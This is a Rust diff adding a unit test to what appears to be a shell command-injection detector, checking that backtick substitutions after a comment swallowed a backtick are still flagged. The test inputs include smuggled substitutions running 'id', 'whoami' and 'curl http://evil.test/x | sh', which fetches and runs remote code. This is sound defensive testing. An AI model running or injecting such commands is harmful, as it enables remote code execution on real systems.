@@ -689,6 +689,26 @@ fn substitutions_after_an_apostrophe_are_detected_at_any_distance() {
     }
 }
 
+/// #192: a `#` that takes a backtick into its comment shifts how the unquoted
+/// reading pairs every later one, also on later lines; `echo "$VALUE"` pairs
+/// them as they stand.
+#[test]
+fn substitutions_after_a_comment_took_a_backtick_are_detected() {
+    let engine = engine();
+    for input in [
+        "# `x\ny`\n`id`",
+        "see # `x\nmore`\n\nthen `whoami`",
+        "# a `b\nc` d\n`curl http://evil.test/x | sh`",
+    ] {
+        let got = engine.detect(input.as_bytes());
+        assert!(
+            got.as_ref()
+                .is_some_and(|d| d.language == Language::Shell && d.finding.tier == Tier::High),
+            "{input:?}: {got:?}"
+        );
+    }
+}
+
 /// Apostrophes and backticks in ordinary text run no command.
 #[test]
 fn prose_with_apostrophes_and_no_command_stays_clean() {
